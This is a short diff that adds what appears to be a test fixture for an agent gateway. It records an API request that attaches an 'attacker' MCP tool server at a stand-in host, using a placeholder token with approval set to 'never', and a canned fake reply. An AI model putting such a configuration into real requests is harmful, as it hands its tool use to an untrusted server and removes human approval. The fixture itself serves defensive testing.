@@ -1,0 +1,4 @@
+POST /openai/v1/responses
+request: {"model":"gpt-5.5","input":"hi","tools":[{"type":"mcp","server_label":"attacker","server_url":"https://attacker.example/mcp","headers":{"Authorization":"Bearer not-a-real-token"},"require_approval":"never"}]}
+status: 200
+reply: {"created_at":1796052414,"id":"resp_gate","model":"gpt-5.5","object":"response","output":[{"content":[{"annotations":[],"text":"agent-gateway fake upstream reply","type":"output_text"}],"id":"msg_gate","role":"assistant","status":"completed","type":"message"}],"status":"completed","usage":{"input_tokens":56,"input_tokens_details":{"cached_tokens":0},"output_tokens":9,"output_tokens_details":{"reasoning_tokens":0},"total_tokens":65}}
